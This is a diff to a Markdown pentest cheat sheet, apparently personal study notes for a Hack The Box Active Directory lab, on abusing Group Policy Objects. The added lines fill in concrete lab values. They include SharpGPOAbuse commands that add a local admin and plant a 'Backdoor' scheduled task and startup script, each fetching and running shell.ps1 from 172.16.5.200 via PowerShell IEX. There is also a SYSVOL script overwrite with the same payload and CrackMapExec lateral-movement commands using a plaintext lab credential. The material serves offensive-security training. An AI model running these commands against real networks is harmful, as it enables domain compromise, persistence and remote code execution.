@@ -78,7 +78,7 @@ gpresult /h gpo_report.html
 ### GPO ACL Misconfiguration Checklist
 - [ ] Identify GPO GUID and Name
 - [ ] Check GPO Object ACLs for Write/Modify rights
-- [ ] Locate GPO folder in SYSVOL (`\\<DOMAIN>\SYSVOL\<DOMAIN>\Policies\<GUID>`)
+- [ ] Locate GPO folder in SYSVOL (`\\inlanefreight.local\SYSVOL\inlanefreight.local\Policies\<GUID>`)
 - [ ] Check ACLs on all `.bat`, `.ps1`, `.vbs`, and `.exe` files inside the GPO folder
 
 ### The "Find Anything Writable" Command
@@ -100,20 +100,20 @@ Get-DomainGPO | Get-ObjectAcl |
 
 ```cmd
 # 1. Add a Local Admin (Most Common)
-SharpGPOAbuse.exe --AddLocalAdmin --UserAccount <your_user> --GPOName "<Target_GPO_Name>"
+SharpGPOAbuse.exe --AddLocalAdmin --UserAccount forend --GPOName "<Target_GPO_Name>"
 
 # 2. Create a Scheduled Task (Immediate Code Exec / Reverse Shell)
-SharpGPOAbuse.exe --AddScheduledTask --TaskName "Backdoor" --Command "C:\Windows\System32\cmd.exe" --Arguments "/c powershell -ep bypass -c IEX(New-Object Net.WebClient).DownloadString('http://<YOUR_IP>/shell.ps1')" --GPOName "<Target_GPO_Name>"
+SharpGPOAbuse.exe --AddScheduledTask --TaskName "Backdoor" --Command "C:\Windows\System32\cmd.exe" --Arguments "/c powershell -ep bypass -c IEX(New-Object Net.WebClient).DownloadString('http://172.16.5.200/shell.ps1')" --GPOName "<Target_GPO_Name>"
 
 # 3. Add a Computer Startup Script
-SharpGPOAbuse.exe --AddComputerScript --ScriptName "backdoor.bat" --ScriptContents "powershell -ep bypass -c IEX(New-Object Net.WebClient).DownloadString('http://<YOUR_IP>/shell.ps1')" --GPOName "<Target_GPO_Name>"
+SharpGPOAbuse.exe --AddComputerScript --ScriptName "backdoor.bat" --ScriptContents "powershell -ep bypass -c IEX(New-Object Net.WebClient).DownloadString('http://172.16.5.200/shell.ps1')" --GPOName "<Target_GPO_Name>"
 ```
 
 ### Attack Vector 2: SYSVOL Script Overwrite (Hidden Path)
 If you don't have rights to edit the GPO object, but you have write access to the script it executes:
 ```powershell
 # Overwrite the legitimate startup script with a malicious one
-echo "powershell -ep bypass -c IEX(New-Object Net.WebClient).DownloadString('http://<ATTACKER_IP>/shell.ps1')" > \\inlanefreight.local\SYSVOL\inlanefreight.local\Policies\{<GPO_GUID>}\Machine\Scripts\Startup\legit_script.bat
+echo "powershell -ep bypass -c IEX(New-Object Net.WebClient).DownloadString('http://172.16.5.200/shell.ps1')" > \\inlanefreight.local\SYSVOL\inlanefreight.local\Policies\{<GPO_GUID>}\Machine\Scripts\Startup\legit_script.bat
 ```
 
 ---
@@ -131,10 +131,10 @@ gpupdate /force
 Once the GPO applies and you are a local admin (or have a SYSTEM shell), use standard lateral movement techniques:
 ```bash
 # Check local admin access across the domain
-crackmapexec smb <TARGET_SUBNET>/24 -u <your_user> -p '<password>' --local-auth
+crackmapexec smb <TARGET_SUBNET>/24 -u forend -p 'Klmcargo2' --local-auth
 
 # Execute commands via WMI/WinRM
-crackmapexec winrm <TARGET_IP> -u <your_user> -p '<password>' -x "whoami"
+crackmapexec winrm 172.16.5.25 -u forend -p 'Klmcargo2' -x "whoami"
 ```
 
 ---
@@ -171,10 +171,10 @@ GPO Abuse -> Enumerate GPOs -> Check ACLs & SYSVOL Scripts -> Exploit (Modify GP
 
 ## 🔗 Related Topics
 
-- [[Active Directory ACL Abuse]]
-- [[Lateral Movement Techniques]]
-- [[Active Directory Persistence]]
-- [[SYSVOL Enumeration]]
+- [[📜 13_ACL_Abuse]]
+- [[🍘 CrackMapExec-Flow]]
+- [[🔏 Persistence]]
+- **SYSVOL / GPP enumeration**
 
 ---
 
@@ -184,4 +184,3 @@ GPO Abuse -> Enumerate GPOs -> Check ACLs & SYSVOL Scripts -> Exploit (Modify GP
 - [ ] HTB Machine: Forest (GPO / ACL focus)
 - [ ] HTB Machine: Active (GPP Passwords in SYSVOL)
 - [ ] Replicate SharpGPOAbuse locally in a test AD environment
-```
